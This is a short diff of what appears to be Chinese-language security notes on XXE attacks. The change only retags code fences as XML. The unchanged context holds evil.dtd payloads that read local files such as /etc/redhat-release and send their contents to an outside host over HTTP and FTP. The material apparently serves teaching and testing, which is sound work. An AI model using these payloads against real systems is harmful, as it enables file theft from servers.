@@ -155,14 +155,14 @@ payloads：
 evil.dtd代码：
 
 http协议：
-```
+```xml
 <!ENTITY % data SYSTEM "file:///tmp/x">
 <!ENTITY % payload "<!ENTITY &#37; send SYSTEM 'http://test.joychou.org/?data=%data;'>">
 %payload;
 %send;
 ```
 ftp协议：
-```dtd
+```xml
 <!ENTITY % data SYSTEM "file:///etc/redhat-release">
 <!ENTITY % payload "<!ENTITY &#37; send SYSTEM 'ftp://fakeuser:fakepass@test.joychou.org:2121/%data;'>">
 %payload;
